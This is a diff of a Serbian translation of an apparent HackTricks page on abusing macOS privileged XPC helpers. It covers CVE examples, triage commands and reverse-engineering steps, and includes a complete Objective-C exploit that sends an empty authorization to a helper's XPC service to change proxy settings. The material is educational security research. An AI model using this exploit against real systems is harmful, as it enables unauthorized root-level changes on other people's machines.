+- **CVE-2025-25251 – помоћни програм FortiClient Mac**: FortiClient Mac верзије 7.0.0–7.0.14, 7.2.0–7.2.8 и 7.4.0–7.4.2 прихватале су посебно обликоване XPC поруке које су стизале до привилегованог помоћног програма без механизама за проверу овлашћења. Пошто је помоћни програм веровао сопственом привилегованом објекту `AuthorizationRef`, сваки локални корисник који је могао да шаље поруке услузи могао је да је наведе да изврши произвољне промене конфигурације или команде са правима root корисника. Детаљи су у [сажетку безбедносног упозорења компаније SentinelOne](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/).<sup>[[5]](#references)</sup>
 
-- Kada aplikacija isporučuje i GUI i helper, uporedite njihove code requirements i proverite da li `shouldAcceptNewConnection` zaključava listener pomoću `-setCodeSigningRequirement:` (ili validira `SecCodeCopySigningInformation`). Nedostatak provera obično dovodi do CWE-863 scenarija, kao u slučaju Jamf-a. Brzi pregled izgleda ovako:
+#### <span class="translation-source-anchor" id="rapid-triage-tips"></span>Савети за брзу тријажу
+
+- Када апликација испоручује и графички интерфејс и помоћни програм, упоредите њихове захтеве за код и проверите да ли `shouldAcceptNewConnection` закључава слушалац помоћу `-setCodeSigningRequirement:` (или проверава `SecCodeCopySigningInformation`). Недостајуће провере обично доводе до случајева CWE-863, попут случаја са Jamf-ом. Брз увид изгледа овако:
+
 ```bash
 codesign --display --requirements - /Applications/Jamf\ Compliance\ Editor.app
 ```
-- Uporedite šta helper *misli* da autorizuje sa onim što klijent prosleđuje. Prilikom reverse engineering-a, postavite breakpoint na `AuthorizationCopyRights` i potvrdite da `AuthorizationRef` potiče iz `AuthorizationCreateFromExternalForm` (obezbeđuje ga klijent), a ne iz sopstvenog privilegovanog konteksta helper-a; u suprotnom ste verovatno pronašli obrazac CWE-863, sličan prethodnim slučajevima.
 
-## Reverzno analiziranje autorizacije
+- Упоредите шта помоћни програм *мисли* да овлашћује са оним што клијент доставља. При реверзном инжењерингу поставите тачку прекида на `AuthorizationCopyRights` и потврдите да `AuthorizationRef` потиче од `AuthorizationCreateFromExternalForm` (доставио га је клијент), а не из сопственог привилегованог контекста помоћног програма; у супротном сте вероватно пронашли образац CWE-863 сличан претходним случајевима.
 
-### Provera da li se koristi EvenBetterAuthorization
+## <span class="translation-source-anchor" id="reversing-authorization"></span>Реверзни инжењеринг ауторизације
 
-Ako pronađete funkciju: **`[HelperTool checkAuthorization:command:]`**, proces verovatno koristi prethodno opisanu šemu za autorizaciju:
+### <span class="translation-source-anchor" id="checking-if-evenbetterauthorization-is-used"></span>Провера да ли се користи EvenBetterAuthorization
+
+Ако пронађете функцију: **`[HelperTool checkAuthorization:command:]`** , вероватно се у процесу користи претходно поменута шема за ауторизацију:
 
 <figure><img src="../../../../../images/image (42).png" alt=""><figcaption></figcaption></figure>
 
-Ako ova funkcija poziva API-je kao što su `AuthorizationCreateFromExternalForm`, `authorizationRightForCommand`, `AuthorizationCopyRights` i `AuthorizationFree`, koristi obrazac [**EvenBetterAuthorizationSample**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L101-L154).
+Ако ова функција позива API-је као што су `AuthorizationCreateFromExternalForm`, `authorizationRightForCommand`, `AuthorizationCopyRights` и `AuthorizationFree`, користи образац [**EvenBetterAuthorizationSample**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L101-L154).
 
-Proverite **`/var/db/auth.db`** da biste videli da li je moguće dobiti dozvole za pozivanje neke privilegovane radnje bez interakcije korisnika.
+Проверите **`/var/db/auth.db`** да бисте утврдили да ли је могуће добити дозволе за позивање неке привилеговане радње без интеракције са корисником.
 
-### Komunikacija protokola
+### <span class="translation-source-anchor" id="protocol-communication"></span>Комуникација протоколом
 
-Zatim morate pronaći šemu protokola kako biste mogli da uspostavite komunikaciju sa XPC servisom.
+Затим треба да пронађете шему протокола да бисте могли да успоставите комуникацију са XPC услугом.
 
-Funkcija **`shouldAcceptNewConnection`** ukazuje na izvezeni protokol:
+Funkcija **`shouldAcceptNewConnection`** označava protokol koji se izvozi:
 
 <figure><img src="../../../../../images/image (44).png" alt=""><figcaption></figcaption></figure>
 
-U ovom slučaju imamo isto što i u EvenBetterAuthorizationSample-u; [**proverite ovu liniju**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L94).
+U ovom slučaju, isto je kao u primeru EvenBetterAuthorizationSample, [**pogledajte ovaj red**](https://github.com/brenwell/EvenBetterAuthorizationSample/blob/e1052a1855d3a5e56db71df5f04e790bfd4389c4/HelperTool/HelperTool.m#L94).
 
-Kada znate naziv korišćenog protokola, moguće je **izvući njegovu definiciju zaglavlja** pomoću:
+Kada znamo naziv protokola koji se koristi, možemo da **izvezemo definiciju njegovog zaglavlja** pomoću:
+
 ```bash
 class-dump /Library/PrivilegedHelperTools/com.example.HelperTool
 
@@ -325,33 +346,37 @@ class-dump /Library/PrivilegedHelperTools/com.example.HelperTool
 @end
 [...]
 ```
-Na kraju, samo treba da saznamo **name of the exposed Mach Service** kako bismo uspostavili komunikaciju sa njim. Postoji nekoliko načina da to pronađemo:
 
-- U **`[HelperTool init]`**, gde možete videti Mach Service koji se koristi:
+Na kraju, treba samo da saznamo **naziv izložene Mach usluge** da bismo uspostavili komunikaciju s njom. Postoji nekoliko načina da to saznamo:
+
+- U metodi **`[HelperTool init]`** , gde možete da vidite Mach uslugu koja se koristi:
 
 <figure><img src="../../../../../images/image (41).png" alt=""><figcaption></figcaption></figure>
 
-- U launchd plist fajlu:
+- U plist datoteci za launchd:
+
 ```xml
 cat /Library/LaunchDaemons/com.example.HelperTool.plist
 
 [...]
 
-<key>MachServices</key>
-<dict>
-<key>com.example.HelperTool</key>
-<true/>
-</dict>
+	<key>MachServices</key>
+	<dict>
+		<key>com.example.HelperTool</key>
+		<true/>
+	</dict>
 [...]
 ```
-### Primer eksploatacije
 
-U ovom primeru kreiraju se:
+### <span class="translation-source-anchor" id="exploit-example"></span>Primer eksploatacije
+
+U ovom primeru se kreira:
 
 - Definicija protokola sa funkcijama
-- Prazna autentifikacija koja se koristi za zahtev za pristup
-- Veza sa XPC servisom
-- Poziv funkcije ako je veza uspešna
+- Prazna autorizacija koja se koristi za zahtev za pristup
+- Veza sa XPC uslugom
+- Poziv funkcije ako je veza uspešno uspostavljena
+
 ```objectivec
 // gcc -framework Foundation -framework Security expl.m -o expl
 
@@ -371,79 +396,80 @@ static NSString* XPCServiceName = @"com.example.XPCHelper";
 @end
 
 int main(void) {
-NSData *authData;
-OSStatus status;
-AuthorizationExternalForm authForm;
-AuthorizationRef authReference = {0};
-NSString *proxyAddress = @"127.0.0.1";
-NSString *proxyPort = @"4444";
-Boolean isProxyEnabled = true;
+    NSData *authData;
+    OSStatus status;
+    AuthorizationExternalForm authForm;
+    AuthorizationRef authReference = {0};
+    NSString *proxyAddress = @"127.0.0.1";
+    NSString *proxyPort = @"4444";
+    Boolean isProxyEnabled = true;
 
-// Create an empty authorization reference
-status = AuthorizationCreate(NULL, kAuthorizationEmptyEnvironment, kAuthorizationFlagDefaults, &authReference);
-const char* errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
-NSLog(@"OSStatus: %s", errorMsg);
+    // Create an empty authorization reference
+    status = AuthorizationCreate(NULL, kAuthorizationEmptyEnvironment, kAuthorizationFlagDefaults, &authReference);
+    const char* errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
+    NSLog(@"OSStatus: %s", errorMsg);
 
-// Convert the authorization reference to an external form
-if (status == errAuthorizationSuccess) {
-status = AuthorizationMakeExternalForm(authReference, &authForm);
-errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
-NSLog(@"OSStatus: %s", errorMsg);
-}
+    // Convert the authorization reference to an external form
+    if (status == errAuthorizationSuccess) {
+        status = AuthorizationMakeExternalForm(authReference, &authForm);
+        errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
+        NSLog(@"OSStatus: %s", errorMsg);
+    }
 
-// Convert the external form to NSData for transmission
-if (status == errAuthorizationSuccess) {
-authData = [[NSData alloc] initWithBytes:&authForm length:sizeof(authForm)];
-errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
-NSLog(@"OSStatus: %s", errorMsg);
-}
+    // Convert the external form to NSData for transmission
+    if (status == errAuthorizationSuccess) {
+        authData = [[NSData alloc] initWithBytes:&authForm length:sizeof(authForm)];
+        errorMsg = CFStringGetCStringPtr(SecCopyErrorMessageString(status, nil), kCFStringEncodingMacRoman);
+        NSLog(@"OSStatus: %s", errorMsg);
+    }
 
-// Ensure the authorization was successful
-assert(status == errAuthorizationSuccess);
+    // Ensure the authorization was successful
+    assert(status == errAuthorizationSuccess);
 
-// Establish an XPC connection
-NSString *serviceName = XPCServiceName;
-NSXPCConnection *xpcConnection = [[NSXPCConnection alloc] initWithMachServiceName:serviceName options:0x1000];
-NSXPCInterface *xpcInterface = [NSXPCInterface interfaceWithProtocol:@protocol(XPCHelperProtocol)];
-[xpcConnection setRemoteObjectInterface:xpcInterface];
-[xpcConnection resume];
+    // Establish an XPC connection
+    NSString *serviceName = XPCServiceName;
+    NSXPCConnection *xpcConnection = [[NSXPCConnection alloc] initWithMachServiceName:serviceName options:0x1000];
+    NSXPCInterface *xpcInterface = [NSXPCInterface interfaceWithProtocol:@protocol(XPCHelperProtocol)];
+    [xpcConnection setRemoteObjectInterface:xpcInterface];
+    [xpcConnection resume];
 
-// Handle errors for the XPC connection
-id remoteProxy = [xpcConnection remoteObjectProxyWithErrorHandler:^(NSError *error) {
-NSLog(@"[-] Connection error");
-NSLog(@"[-] Error: %@", error);
-}];
+    // Handle errors for the XPC connection
+    id remoteProxy = [xpcConnection remoteObjectProxyWithErrorHandler:^(NSError *error) {
+        NSLog(@"[-] Connection error");
+        NSLog(@"[-] Error: %@", error);
+    }];
 
-// Log the remote proxy and connection objects
-NSLog(@"Remote Proxy: %@", remoteProxy);
-NSLog(@"XPC Connection: %@", xpcConnection);
+    // Log the remote proxy and connection objects
+    NSLog(@"Remote Proxy: %@", remoteProxy);
+    NSLog(@"XPC Connection: %@", xpcConnection);
 
-// Use the legacy method to configure the proxy
-[remoteProxy legacyConfigureProxyWithAuthorization:authData enabled:isProxyEnabled host:proxyAddress port:proxyPort reply:^(NSError *error, BOOL success) {
-NSLog(@"Response: %@", error);
-}];
+    // Use the legacy method to configure the proxy
+    [remoteProxy legacyConfigureProxyWithAuthorization:authData enabled:isProxyEnabled host:proxyAddress port:proxyPort reply:^(NSError *error, BOOL success) {
+        NSLog(@"Response: %@", error);
+    }];
 
-// Allow some time for the operation to complete
-[NSThread sleepForTimeInterval:10.0f];
+    // Allow some time for the operation to complete
+    [NSThread sleepForTimeInterval:10.0f];
 
-NSLog(@"Finished!");
+    NSLog(@"Finished!");
 }
 ```
-## Drugi XPC pomoćnici za eskalaciju privilegija koji su zloupotrebljeni
+
+## <span class="translation-source-anchor" id="other-xpc-privilege-helpers-abused"></span>Ostali zloupotrebljeni pomoćni alati za XPC privilegije
 
 - [https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)<sup>[[8]](#references)</sup>
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Apple Developer — EvenBetterAuthorizationSample](https://developer.apple.com/library/archive/samplecode/EvenBetterAuthorizationSample/Introduction/Intro.html) ([mirror on GitHub](https://github.com/brenwell/EvenBetterAuthorizationSample))
-- [2] [Apple Developer — Servisi autorizacije](https://developer.apple.com/documentation/security/authorization-services)
+- [1] [Apple Developer — EvenBetterAuthorizationSample](https://developer.apple.com/library/archive/samplecode/EvenBetterAuthorizationSample/Introduction/Intro.html) ([kopija na GitHub-u](https://github.com/brenwell/EvenBetterAuthorizationSample))
+- [2] [Apple Developer — Usluge autorizacije](https://developer.apple.com/documentation/security/authorization-services)
 - [3] [Apple Developer — `AuthorizationCopyRights`](https://developer.apple.com/documentation/security/authorizationcopyrights(_:_:_:_:_:))
-- [4] [CVE-2024-4395: Eskalacija privilegija u Jamf Compliance Editor-u](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html)
-- [5] [CVE-2025-25251: Propust eskalacije privilegija u FortiClient Mac-u](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/)
-- [6] [CVE-2025-65842 – Lokalna eskalacija privilegija u Aquarius Desktop-u na macOS-u preko Acustica Audio HelperTool XPC servisa](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/)
-- [7] [CVE-2025-55076 – Lokalna eskalacija privilegija preko Plugin Alliance InstallationHelper XPC servisa](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/)
-- [8] [CVE-2019-8805: Eskalacija privilegija u Apple EndpointSecurity framework-u (SecureLayer7)](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)
-- [9] [Apple Open Source — AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h)
-- [10] [Referenca prava autorizacije (dssw.co.uk)](https://www.dssw.co.uk/reference/authorization-rights/)
+- [4] [CVE-2024-4395: Podizanje privilegija u Jamf Compliance Editor-u](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html)
+- [5] [CVE-2025-25251: Propust za podizanje privilegija u FortiClient-u za Mac](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/)
+- [6] [CVE-2025-65842 – Lokalno podizanje privilegija putem XPC usluge Acustica Audio HelperTool u Aquarius Desktop-u na macOS-u](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/)
+- [7] [CVE-2025-55076 – Lokalno podizanje privilegija putem XPC usluge Plugin Alliance InstallationHelper](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/)
+- [8] [CVE-2019-8805: Podizanje privilegija u Apple EndpointSecurity okviru (SecureLayer7)](https://blog.securelayer7.net/applied-endpointsecurity-framework-previlege-escalation/?utm_source=pocket_shared)
+- [9] [Appleov otvoreni kod — AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h)
+- [10] [Referenca za prava autorizacije (dssw.co.uk)](https://www.dssw.co.uk/reference/authorization-rights/)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
